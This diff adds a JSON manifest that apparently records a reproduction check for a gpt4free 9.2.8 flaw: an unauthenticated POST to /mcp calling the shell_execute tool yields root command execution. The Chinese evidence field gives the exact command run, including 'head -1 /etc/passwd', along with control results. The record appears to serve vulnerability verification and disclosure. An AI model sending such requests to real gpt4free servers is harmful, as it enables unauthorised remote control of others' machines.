@@ -1,0 +1,28 @@
+{
+  "schema": 1,
+  "software": "gpt4free",
+  "version": "9.2.8",
+  "image": {
+    "tag": "g4f:9.2.8",
+    "digest": "sha256:086657e880985fb8348e20427beaa7701b6e1d43a8a6d1f35a0d890250da7b6b",
+    "role": "repro",
+    "tar_sha256": "8fd2e4bf8be4e6d1d97ded24ad6dcef8ce809998fde2920b251a35b166680ea4",
+    "tar_bytes": 345972224
+  },
+  "cves": [
+    {
+      "id": "CVE-2026-156570",
+      "title": "gpt4free through 9.2.8 unauthenticated RCE via POST /mcp shell_execute tool",
+      "verdict": "PASS",
+      "evidence": "gpt4free 9.2.8 容器（无 G4F_API_KEY，sandboxed=true→safe_mode=false，shell_execute=true）：未认证 POST /mcp tools/call shell_execute 执行 'id; echo RCE-RV-aa13015a0cf66eb1929808d4; hostname; head -1 /etc/passwd' -> HTTP 200 exit_code=0 stdout uid=0(root), RCE-RV-aa13015a0cf66eb1929808d4, hostname=8e5412fa3c23, root:x:0:0:root；写入 /tmp/g4f-rce-RV-aa13015a0cf66eb1929808d4.txt 后二次 tools/call 读回 nonce；对照：G4F_API_KEY 实例未认证/错 key 401、正确 key 200 执行同命令；G4F_MCP_SAFE_MODE=1 实例 'Tool shell_execute is disabled ... safe mode'",
+      "verified_on": "sha256:086657e880985fb8348e20427beaa7701b6e1d43a8a6d1f35a0d890250da7b6b",
+      "verified_at": "2026-12-22T18:29:25Z",
+      "nonce": "RV-aa13015a0cf66eb1929808d4",
+      "poc": "poc/cve-2026-156570.py",
+      "pcap": "evidence/CVE-2026-156570.pcap",
+      "pcap_sha256": "29831a04ea73165b34cc26b2cb8af5f8208f675a5c15424ac47dbd4c0c1378f4",
+      "pcap_packets": 177,
+      "report": "REPORT-CVE-2026-156570.md"
+    }
+  ]
+}
